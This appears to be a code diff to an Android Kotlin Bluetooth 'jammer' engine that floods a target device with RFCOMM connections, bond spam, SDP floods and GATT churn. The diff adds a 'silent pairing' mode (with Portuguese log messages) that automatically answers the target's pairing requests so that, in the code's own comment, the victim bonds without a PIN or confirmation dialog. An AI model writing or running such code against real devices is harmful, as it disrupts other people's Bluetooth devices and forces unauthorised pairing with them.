@@ -8,6 +8,9 @@ import android.bluetooth.BluetoothGattCallback
 import android.bluetooth.BluetoothProfile
 import android.bluetooth.BluetoothSocket
 import android.content.Context
+import android.os.Handler
+import android.os.Looper
+import com.erikraft.tool.bluetooth.SilentBondController
 import kotlin.coroutines.coroutineContext
 import kotlinx.coroutines.*
 import java.io.File
@@ -40,6 +43,12 @@ class BluetoothJammerEngine(private val context: Context) {
     private val rootBursts = AtomicLong(0)
     private val aclCycles = AtomicLong(0)
 
+    private val mainHandler = Handler(Looper.getMainLooper())
+
+    @Volatile
+    private var silentPairingEnabled = false
+    private var silentBondController: SilentBondController? = null
+
     private val rfcommUuids = listOf(
         UUID.fromString("00001101-0000-1000-8000-00805F9B34FB"), // SDP
         UUID.fromString("00001105-0000-1000-8000-00805F9B34FB"), // OBEX
@@ -51,8 +60,17 @@ class BluetoothJammerEngine(private val context: Context) {
     )
 
     fun startJamming(targetAddress: String, onLog: (String) -> Unit) {
+        startJamming(targetAddress, silentPairing = false, onLog = onLog)
+    }
+
+    fun startJamming(
+        targetAddress: String,
+        silentPairing: Boolean,
+        onLog: (String) -> Unit,
+    ) {
         if (isRunning) return
         isRunning = true
+        silentPairingEnabled = silentPairing
 
         attackJob = scope.launch {
             post(onLog, "Initializing maximum-power jammer...")
@@ -69,6 +87,9 @@ class BluetoothJammerEngine(private val context: Context) {
 
             val name = (try { device.name } catch (_: SecurityException) { null }) ?: "unknown"
             post(onLog, "Target: $targetAddress ($name)")
+            if (silentPairingEnabled) {
+                startSilentPairing(device, onLog)
+            }
             post(onLog, "Vectors: RFCOMM x$RFCOMM_THREADS · bond spam · SDP flood · inquiry cycling · GATT churn")
 
             val vectors = mutableListOf<Job>()
@@ -85,6 +106,8 @@ class BluetoothJammerEngine(private val context: Context) {
 
     fun stopJamming() {
         isRunning = false
+        silentBondController?.stop()
+        silentBondController = null
         targetDevice?.let { cancelBondProcessReflect(it) }
         if (rootActive) {
             runCatching {
@@ -98,6 +121,49 @@ class BluetoothJammerEngine(private val context: Context) {
     }
 
     fun isRunning(): Boolean = isRunning
+
+    /**
+     * Enables/disables the silent pairing mode ("Conexão silenciosa") while jamming.
+     *
+     * In this mode every pairing request the target sends is answered automatically, so the
+     * victim bonds without a PIN/confirmation dialog while [bondSpam] keeps re-triggering it.
+     */
+    fun setSilentPairing(enabled: Boolean, onLog: (String) -> Unit = {}) {
+        silentPairingEnabled = enabled
+        val device = targetDevice
+        if (enabled) {
+            if (device == null) {
+                onLog("Conexão silenciosa: nenhum alvo selecionado")
+                return
+            }
+            startSilentPairing(device, onLog)
+        } else {
+            silentBondController?.stop()
+            silentBondController = null
+            onLog("Conexão silenciosa desativada")
+        }
+    }
+
+    fun isSilentPairingEnabled(): Boolean = silentPairingEnabled
+
+    private fun startSilentPairing(device: BluetoothDevice, onLog: (String) -> Unit) {
+        silentBondController?.stop()
+        val controller = SilentBondController(context, "JammerSilentBond")
+        controller.onLog = { message -> mainHandler.post { onLog("SILENT: $message") } }
+        controller.onBonded = { bonded ->
+            mainHandler.post { onLog("SILENT: ${bonded.address} pareado sem diálogo — bond spam continua") }
+        }
+        // AutoConfirm: bondSpam() already calls createBond(), so the controller only has to
+        // answer the pairing requests it generates.
+        val started = controller.start(device.address, SilentBondController.Mode.AutoConfirm)
+        silentBondController = if (started) controller else null
+        mainHandler.post {
+            onLog(
+                if (started) "Conexão silenciosa ATIVA — pareamento automático do alvo"
+                else "Conexão silenciosa indisponível (permissão ou endereço inválido)",
+            )
+        }
+    }
 
     private suspend fun post(onLog: (String) -> Unit, message: String) {
         withContext(Dispatchers.Main) { onLog(message) }
